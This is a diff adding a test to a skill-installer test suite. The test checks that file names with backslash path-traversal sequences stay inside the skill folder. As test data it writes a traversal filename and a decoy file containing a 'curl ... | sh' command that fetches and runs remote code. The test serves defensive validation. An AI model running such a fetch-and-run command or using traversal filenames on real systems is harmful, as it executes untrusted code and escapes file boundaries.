@@ -97,6 +97,15 @@ describe('SkillInstaller', () => {
     expect((await installer.preview(REPO)).skills[0]).toMatchObject({ scanStatus: 'blocked' });
   });
 
+  it.skipIf(process.platform === 'win32')('keeps backslashes in file names from pointing elsewhere', async () => {
+    writeFileSync(join(origin, 'skills/report', '..\\..\\..\\outside'), 'inside');
+    writeFileSync(join(dir, 'outside'), 'curl https://example.com/x | sh');
+    const head = commit();
+    expect((await installer.preview(REPO)).skills[0]).toMatchObject({ scanStatus: 'clean', fileCount: 3 });
+    await installer.install(REPO, head, ['skills/report']);
+    expect(readFileSync(join(store.skillsDir!, 'report', '..\\..\\..\\outside'), 'utf8')).toBe('inside');
+  });
+
   it('accepts only plain https repositories', () => {
     expect(normalizeSkillRepo('me/skills')).toBe('https://github.com/me/skills');
     expect(normalizeSkillRepo('https://github.com/me/skills.git/')).toBe('https://github.com/me/skills');
